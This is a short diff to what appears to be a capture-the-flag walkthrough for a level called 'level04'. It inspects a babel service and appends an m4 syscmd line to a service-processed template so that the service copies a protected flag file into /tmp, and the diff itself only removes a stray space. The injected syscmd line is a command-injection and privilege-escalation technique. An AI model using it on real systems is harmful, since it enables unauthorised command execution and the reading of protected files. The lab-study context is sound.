@@ -7,5 +7,5 @@ id
 systemctl cat babel.service
 nano /var/lib/babel/templates/template.m4
 Add the instruction at the end of the file:
-syscmd (`cat /home/flag04/.flag > /tmp/level04_result')
+syscmd(`cat /home/flag04/.flag > /tmp/level04_result')
 cat /tmp/level04_result
